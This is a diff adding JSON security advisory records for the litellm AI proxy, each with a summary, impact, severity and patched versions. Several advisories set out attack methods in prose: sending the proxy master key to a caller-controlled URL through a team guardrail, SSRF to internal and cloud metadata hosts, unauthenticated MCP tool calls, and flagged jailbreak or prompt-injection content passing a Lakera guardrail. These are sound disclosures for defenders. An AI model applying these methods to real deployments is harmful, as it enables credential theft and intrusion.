+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-32cr-5g4j-jxgv"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-64mg-x7c3-hgj7",
+      "ghsaId": "GHSA-64mg-x7c3-hgj7",
+      "cveId": null,
+      "aliases": [],
+      "title": "Team admins can read back the ciphertext of a chosen value from POST /model/new",
+      "summary": "Team admins can read back the ciphertext of a chosen value from POST /model/new",
+      "details": "### Summary\n\nOn a proxy that stores models in the database, a team admin can add a model for their own team with `POST /model/new`. The proxy encrypts every string in the model's `litellm_params` with its salt key before storing it. The response to a team admin returned the stored row without redacting those values, so a team admin could submit any value, for example as `api_key`, and read back that value encrypted under the proxy's salt key.\n\nThe same encryption was also used for gateway authorization codes, which were accepted after checking only their string prefix. Gateway authorization codes are now encrypted in a way that is bound to their purpose, so ciphertext produced by another part of the proxy cannot be redeemed as a code.\n\n### Impact\n\nA team admin could obtain the ciphertext of a value they chose themselves. This does not reveal any other stored value, and it does not expose another team's data or credentials. The risk is that ciphertext made this way could be presented to other parts of the proxy that decrypt values with the same key.\n\nOnly deployments that store models in the database and let team admins add team models are affected. UI and CLI session tokens were already bound to their purpose and could not be forged this way.\n\n### Credits\n\nDiscovered and reported by zx (Jace), manus-use",
+      "severity": "medium",
+      "cvssScore": 4.3,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:N/A:N",
+      "publishedAt": "2026-12-16T22:22:02Z",
+      "updatedAt": "2026-12-16T22:22:02Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-64mg-x7c3-hgj7"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-9g9p-q4rr-2ch5",
+      "ghsaId": "GHSA-9g9p-q4rr-2ch5",
+      "cveId": null,
+      "aliases": [],
+      "title": "Exact response cache returns cached responses to callers on other teams",
+      "summary": "Exact response cache returns cached responses to callers on other teams",
+      "details": "### Summary\n\nWhen response caching is enabled, the proxy stores each response under a cache key built from the request, such as the model, the messages, and the other request parameters. For the exact cache, that key did not include who made the request. Two callers with different keys, teams, or organizations who sent the same request shared one cache entry, so the second caller received the response that was generated for the first. The semantic cache already scoped its entries to the caller.\n\nExact cache entries are now scoped to the caller's team. Keys on the same team still share cached responses, and a user's keys that have no team share only with each other. The scope is set with `cache_params.exact_cache_scope`, which accepts `team` (the default), `key`, or `shared`. Setting it to `shared` restores the old behavior and reintroduces this issue. Entries written before the upgrade are not read under the default scope, so the cache starts cold after upgrading.\n\n### Impact\n\nA user with a valid API key could receive a response that was generated for another key, team, or organization, if they sent a request identical to one that caller had already sent. That includes the model, the full message content, and the other parameters that are part of the cache key. This can disclose another caller's model output, and it can return an answer that was produced under a different caller's context.\n\nOnly deployments that have response caching enabled, and that share one cache between callers who should be kept apart, are affected.\n\n### Workarounds\n\nUntil you can upgrade, turn off response caching for deployments that serve callers who must not see each other's responses, or give each group of callers its own cache namespace or cache instance.",
+      "severity": "medium",
+      "cvssScore": 4.2,
+      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:U/C:L/I:L/A:N",
+      "publishedAt": "2026-12-16T22:21:53Z",
+      "updatedAt": "2026-12-16T22:21:53Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-9g9p-q4rr-2ch5"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-3r6x-69x7-386g",
+      "ghsaId": "GHSA-3r6x-69x7-386g",
+      "cveId": null,
+      "aliases": [],
+      "title": "Project vector store allowlists are accepted but not enforced on requests",
+      "summary": "Project vector store allowlists are accepted but not enforced on requests",
+      "details": "### Summary\n\n`/project/new` and `/project/update` accept an `object_permission` for a project, which can list the vector stores that keys in the project may use. The proxy stored this setting, but it did not load it when it authenticated a request. The vector store access check looked only at the key's and the team's permissions, so the project's list was never applied.\n\nThe vector store access check now also applies the project's `object_permission.vector_stores` list, and returns HTTP 401 for a vector store outside it. Projects with no vector store list, or an empty one, behave as before.\n\n### Impact\n\nA key that belongs to a project with a vector store allowlist could query vector stores outside that list, as long as the key's own or its team's permissions allowed them. An admin who relied on the project setting to keep a project away from certain vector stores did not get that restriction. Vector stores that the key and team permissions did not allow stayed out of reach.\n\nOnly deployments that set `object_permission` on projects are affected.",
+      "severity": "low",
+      "cvssScore": 3.1,
+      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:U/C:N/I:L/A:N",
+      "publishedAt": "2026-12-16T22:21:37Z",
+      "updatedAt": "2026-12-16T22:21:37Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-3r6x-69x7-386g"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-88j6-m55w-9whj",
+      "ghsaId": "GHSA-88j6-m55w-9whj",
+      "cveId": null,
+      "aliases": [],
+      "title": "Lakera guardrail ignores Lakera's flagged verdict when category thresholds are set",
+      "summary": "Lakera guardrail ignores Lakera's flagged verdict when category thresholds are set",
+      "details": "### Summary\n\nThe Lakera guardrail blocks a request when Lakera's response marks it as `flagged`. The guardrail also accepts `category_thresholds`, which let you set your own score threshold for the `jailbreak` and `prompt_injection` categories. Once any threshold was configured, the guardrail only compared those category scores and stopped reading the `flagged` verdict. A request that Lakera flagged for another category, or flagged without returning category scores, was allowed through.\n\nThe `flagged` verdict now applies unless a configured threshold has already decided the flagged category, and the request is rejected with HTTP 400 as it is when no thresholds are set. Categories with a threshold are decided by that threshold, as before. Setting `general_settings.lakera_flagged_verdict_with_thresholds` to `false` restores the old behavior and reintroduces this issue.\n\n### Impact\n\nOn a deployment that set `category_thresholds` on the Lakera guardrail, content that Lakera flagged in a category without a threshold reached the model. Nothing in the logs showed that the verdict had been skipped. A user of such a deployment could send content the guardrail was expected to block.\n\nOnly deployments that use the Lakera guardrail with `category_thresholds` configured are affected.\n\n### Workarounds\n\nUntil you can upgrade, remove `category_thresholds` from the Lakera guardrail's configuration, so the guardrail blocks on Lakera's `flagged` verdict.",
+      "severity": "low",
+      "cvssScore": 3.1,
+      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:U/C:N/I:L/A:N",
+      "publishedAt": "2026-12-16T22:21:28Z",
+      "updatedAt": "2026-12-16T22:21:28Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-88j6-m55w-9whj"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-grcm-25j3-jhgf",
+      "ghsaId": "GHSA-grcm-25j3-jhgf",
+      "cveId": null,
+      "aliases": [],
+      "title": "Organization admins can read the audit log of the whole proxy through /audit",
+      "summary": "Organization admins can read the audit log of the whole proxy through /audit",
+      "details": "### Summary\n\n`GET /audit` and `GET /audit/{id}` return the proxy's audit log. These routes were reachable by organization admins, a role that is limited to one organization, and the endpoints did not check the caller's role or limit the results to the caller's organization. An organization admin could list and read audit entries for every organization on the proxy.\n\nBoth endpoints now require the proxy admin or proxy admin viewer role, and return HTTP 403 to every other caller.\n\n### Impact\n\nAn organization admin could read audit entries that record changes to keys, teams, users, models, and settings in other organizations. The entries show who changed what and the values before and after, which reveals the names and structure of other tenants. Secret values such as keys are masked when audit entries are written, so they were not exposed.\n\nOnly deployments with audit logs enabled, which is an enterprise feature, and with organization admins who are not proxy admins are affected.\n\n### Credits\n\nDiscovered and reported by Thai Son Dinh from VinSOC Labs (R&D)",
+      "severity": "low",
+      "cvssScore": 2.7,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:H/UI:N/S:U/C:L/I:N/A:N",
+      "publishedAt": "2026-12-16T22:21:20Z",
+      "updatedAt": "2026-12-16T22:21:20Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-grcm-25j3-jhgf"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-qrcj-4j5h-p4h3",
+      "ghsaId": "GHSA-qrcj-4j5h-p4h3",
+      "cveId": null,
+      "aliases": [],
+      "title": "Approved team-submitted guardrails could read proxy secrets and receive other teams' requests",
+      "summary": "Approved team-submitted guardrails could read proxy secrets and receive other teams' requests",
+      "details": "### Summary\r\n\r\nA team can submit a guardrail with `POST /guardrails/register`, and it becomes active once a proxy admin approves it. Two problems affected these guardrails after approval.\r\n\r\nFirst, the proxy resolved `os.environ/NAME` references in the guardrail's `api_key` and `api_base` from its own environment. This lookup is meant for configuration that the operator writes. A team could submit a guardrail with `api_key` set to `os.environ/LITELLM_MASTER_KEY` and a callback URL they control, and the proxy sent the master key to that URL on each guardrail call.\r\n\r\nSecond, a team guardrail submitted with `default_on: true` ran on every team's requests, and the content of those requests was sent to the submitting team's callback.\r\n\r\nA team-submitted guardrail now keeps `os.environ/` references as literal text, and it runs only on requests made with its own team's keys. Guardrails defined in the config file or created by a proxy admin are unchanged. Setting `general_settings.team_guardrails_resolve_os_environ` or `general_settings.team_guardrails_apply_to_all_teams` to `true` restores the old behavior and reintroduces the matching issue.\r\n\r\n### Impact\r\n\r\nThe attack requires a proxy admin to approve the submitted guardrail.\r\n\r\nAfter approval, a team member could obtain any secret available to the proxy's secret lookup. If that includes the master key, they get full administrative access to the proxy. They could also read the messages, tool calls, and metadata of requests made by other teams.\r\n\r\nIf you approved team-submitted guardrails on an affected version, review them. Delete any you do not recognize, and rotate every secret that one of them referenced. After upgrading, an approved team guardrail that relied on an `os.environ/` reference sends the literal text instead, so the team needs to resubmit it with the value itself.",
+      "severity": "high",
+      "cvssScore": 8,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:U/C:H/I:H/A:H",
+      "publishedAt": "2026-12-16T22:21:11Z",
+      "updatedAt": "2026-12-16T22:21:11Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-qrcj-4j5h-p4h3"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-xxg4-3v2c-w2vc",
+      "ghsaId": "GHSA-xxg4-3v2c-w2vc",
+      "cveId": null,
+      "aliases": [],
+      "title": "SAP service key sent as api_key in a request lets callers send proxy requests to arbitrary hosts",
+      "summary": "SAP service key sent as api_key in a request lets callers send proxy requests to arbitrary hosts",
+      "details": "### Summary\r\n\r\nThe SAP Generative AI Hub provider reads its `api_key` as a JSON SAP service key, which contains the URLs the proxy requests a token from and sends model requests to. The proxy accepted an `api_key` in the request body for `sap/*` models even when `general_settings.allow_client_side_credentials` was off, and it used that value in place of the service key configured on the deployment. A caller could send a service key with URLs of their choosing. The proxy then sent its token request to that URL and returned the response body to the caller in the error message.\r\n\r\nThe proxy now rejects an `api_key` that is a JSON object with HTTP 401, in the request body or in a forwarded `x-api-key` header, unless `general_settings.allow_client_side_credentials` is set to `true`. This applies to every provider. Plain string keys are not affected.\r\n\r\n### Impact\r\n\r\nAny user with a key that can call a `sap/*` model could make the proxy send requests to hosts reachable from it, including internal network services and cloud metadata endpoints, and read the responses. Depending on what is reachable from the proxy, this can expose internal data and credentials.\r\n\r\nIf you ran an affected version with SAP models reachable by untrusted key holders, rotate any credentials the proxy host could reach.\r\n\r\n### Workarounds\r\n\r\nUntil you can upgrade, remove `sap/*` models from the keys and teams of users you do not trust.\r\n\r\n### Credit\r\n\r\nReported by Nguyen Tang Nguyen of Hasaki CyberSecurity",
+      "severity": "high",
+      "cvssScore": 8.5,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:L/A:N",
+      "publishedAt": "2026-12-16T22:21:02Z",
+      "updatedAt": "2026-12-16T22:21:02Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-xxg4-3v2c-w2vc"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-3j2q-w3f4-h3qp",
+      "ghsaId": "GHSA-3j2q-w3f4-h3qp",
+      "cveId": null,
+      "aliases": [],
+      "title": "Langfuse pass-through follows redirects to internal hosts when a key or team sets its own Langfuse host",
+      "summary": "Langfuse pass-through follows redirects to internal hosts when a key or team sets its own Langfuse host",
+      "details": "### Summary\r\n\r\nThe `/langfuse/*` pass-through route forwards requests to a Langfuse host. A key or team can supply its own host through the `langfuse_host`, `langfuse_public_key`, and `langfuse_secret_key` callback settings. The proxy checked that host before sending the request and refused private and internal addresses, but it then followed redirects without checking where they led. A host that passed the check could redirect the request to an internal address, and the proxy returned that response to the caller. A 307 or 308 redirect keeps the request method and body, so this applied to write requests as well as reads.\r\n\r\nThe proxy now checks every redirect on this route and returns HTTP 400 for a redirect to a blocked address. A redirect to a different origin no longer receives the caller's credentials or `x-pass-*` headers. If you rely on a redirect to an internal Langfuse host, add its host and port to `general_settings.user_url_allowed_hosts`.\r\n\r\n### Impact\r\n\r\nDeployments that only set the Langfuse host with the `LANGFUSE_HOST` environment variable are not affected.\r\n\r\nA user who can call `/langfuse/*` and set Langfuse callback settings on their key or team could make the proxy send requests to hosts reachable from it, including internal network services and cloud metadata endpoints, and read the responses. They could also send write requests to internal services that accept unauthenticated requests. Depending on what is reachable from the proxy, this can expose internal data and credentials.\r\n\r\n### Workarounds\r\n\r\nUntil you can upgrade, block `/langfuse` and its sub-routes at your ingress or reverse proxy if you do not use the Langfuse pass-through.",
+      "severity": "high",
+      "cvssScore": 8.5,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:L/A:N",
+      "publishedAt": "2026-12-16T22:20:21Z",
+      "updatedAt": "2026-12-16T22:20:21Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-3j2q-w3f4-h3qp"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-f67f-9557-458c",
+      "ghsaId": "GHSA-f67f-9557-458c",
+      "cveId": null,
+      "aliases": [],
+      "title": "Pass-through endpoints with a non-boolean auth value such as \"true\" accept unauthenticated requests",
+      "summary": "Pass-through endpoints with a non-boolean auth value such as \"true\" accept unauthenticated requests",
+      "details": "### Summary\r\n\r\nA pass-through endpoint defined under `general_settings.pass_through_endpoints` in the config file has an `auth` setting that controls whether callers need a LiteLLM key. The proxy read this setting one way when it registered the route and another way when it handled a request. A value such as `auth: \"true\"`, `auth: \"yes\"`, or `auth: 1` was treated as protected in the first place, but only the boolean `auth: true` was treated as protected in the second. An endpoint configured with one of those values looked protected and still accepted requests without a key.\r\n\r\nThe proxy now reads the setting the same way in both places. The values `\"true\"`, `\"yes\"`, `\"y\"`, `\"on\"`, `\"t\"`, `\"1\"`, and `1` all require a key, and a request without one returns HTTP 401. Before upgrading, check your pass-through endpoints for these values and make sure each client has a key that can call the route. A blank or unrecognized value, such as `auth: null` or `auth: \"maybe\"`, can still leave a route public, so use `auth: true` to require a key.\r\n\r\n### Impact\r\n\r\nAn unauthenticated remote caller could send requests to an affected pass-through endpoint. The proxy forwarded them to the upstream with the headers the operator configured, which can include the upstream's credentials, and returned the response.\r\n\r\nEndpoints configured with the boolean `auth: true`, and endpoints created through the management API or dashboard, are not affected.\r\n\r\n### Workarounds\r\n\r\nUntil you can upgrade, change the `auth` value on each pass-through endpoint in your config file to the unquoted boolean `true`.",
+      "severity": "high",
+      "cvssScore": 8.2,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:L/A:N",
+      "publishedAt": "2026-12-16T22:20:12Z",
+      "updatedAt": "2026-12-16T22:20:12Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-f67f-9557-458c"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-jf5m-38r6-hv7v",
+      "ghsaId": "GHSA-jf5m-38r6-hv7v",
+      "cveId": null,
+      "aliases": [],
+      "title": "Responses API requests that name a toolset can call tools on MCP servers the key was not granted",
+      "summary": "Responses API requests that name a toolset can call tools on MCP servers the key was not granted",
+      "details": "### Summary\r\n\r\nA virtual key can be granted an MCP toolset, which is a saved group of tools from one or more MCP servers. On `POST /v1/responses`, a request can name the toolsets and MCP servers it wants the model to use. When a request named a toolset the key was granted together with another registered MCP server, the proxy checked the key's access to the toolset but added the other server without checking it. The model was then offered that server's tools, and the proxy ran them without checking server access again. A direct MCP request to the same server with the same key was correctly refused with HTTP 403.\r\n\r\nThe proxy now offers the model only the named servers the key already has access to, and it checks server access again before running each tool. A tool call on a server the key cannot use is rejected with HTTP 403.\r\n\r\n### Impact\r\n\r\nAny user with a virtual key that was granted at least one toolset could call tools on other MCP servers registered on the proxy and read the results. What this exposes depends on those servers. Their tools may read data or make changes in the systems they connect to.",
+      "severity": "high",
+      "cvssScore": 8.1,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N",
+      "publishedAt": "2026-12-16T22:20:02Z",
+      "updatedAt": "2026-12-16T22:20:02Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-jf5m-38r6-hv7v"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-4gmp-6c2c-jx7g",
+      "ghsaId": "GHSA-4gmp-6c2c-jx7g",
+      "cveId": null,
+      "aliases": [],
+      "title": "Stdio MCP servers set to true_passthrough accept tool calls without authentication",
+      "summary": "Stdio MCP servers set to true_passthrough accept tool calls without authentication",
+      "details": "### Summary\r\n\r\nSetting `auth_type: true_passthrough` on an MCP server tells the proxy to skip its own authentication and forward the caller's token to the upstream MCP server, which is expected to authenticate the caller. A stdio MCP server is a local command that the proxy runs, so there is no upstream to do that. As a result, requests to a stdio server with this setting were accepted with no LiteLLM key, and the caller could list the server's tools and call them.\r\n\r\nA stdio server set to `true_passthrough` now requires a LiteLLM sign-in, such as a virtual key, a JWT the proxy validates, or an SSO session. A request without one returns HTTP 401. Setting `general_settings.mcp_stdio_true_passthrough_key_sign_in` to `false` restores the old behavior and reintroduces this issue.\r\n\r\n### Impact\r\n\r\nOnly deployments that have stdio MCP servers enabled and have a stdio server configured with `auth_type: true_passthrough` are affected.\r\n\r\nOn an affected deployment, an unauthenticated remote caller who knows or guesses the server's name could call every tool that server exposes. The tools run as local processes under the proxy's user. If a tool can run commands or read files, this gives the caller code execution on the proxy host or access to its data.\r\n\r\n### Workarounds\r\n\r\nUntil you can upgrade, change the `auth_type` of any stdio MCP server away from `true_passthrough`. Stdio servers with any other auth type require a LiteLLM key.",
+      "severity": "high",
+      "cvssScore": 8.1,
+      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H",
+      "publishedAt": "2026-12-16T22:19:52Z",
+      "updatedAt": "2026-12-16T22:19:52Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-4gmp-6c2c-jx7g"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-4433-x472-8jp4",
+      "ghsaId": "GHSA-4433-x472-8jp4",
+      "cveId": null,
+      "aliases": [],
+      "title": "Non-admin users can create keys owned by other users when the proxy runs in Python's optimized mode",
+      "summary": "Non-admin users can create keys owned by other users when the proxy runs in Python's optimized mode",
+      "details": "### Summary\r\n\r\nWhen a non-admin user calls `POST /key/generate` with a `user_id`, the proxy checks that the `user_id` is the caller's own. That check was written as a Python `assert` statement, and Python removes `assert` statements when it runs in optimized mode, which is enabled with `python -O` or the `PYTHONOPTIMIZE` environment variable. On a proxy started that way the check did not run, so the request succeeded and returned a key owned by the other user.\r\n\r\nThe check now runs in every mode, and the request returns HTTP 403 as it already did on a proxy that is not in optimized mode.\r\n\r\n### Impact\r\n\r\nOnly deployments that run the proxy in optimized mode are affected. The LiteLLM Docker images and the documented ways of starting the proxy do not use it.\r\n\r\nOn an affected deployment, any user with a key that can call `/key/generate` could create a key owned by another user, as long as they knew that user's `user_id`. The new key authenticates with that user's role. If that user is a proxy admin, the caller gets full administrative access to the proxy, including its keys, models, stored credentials, and configuration.\r\n\r\nIf you ran an affected version in optimized mode, review your keys for ones whose `user_id` does not match the user who created them, and delete any you do not recognize.",
+      "severity": "high",
+      "cvssScore": 7.5,
+      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:U/C:H/I:H/A:H",
+      "publishedAt": "2026-12-16T22:19:40Z",
+      "updatedAt": "2026-12-16T22:19:40Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-4433-x472-8jp4"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
     {
       "id": "GHSA-3wpq-8cfx-pc7f",
       "ghsaId": "GHSA-3wpq-8cfx-pc7f",
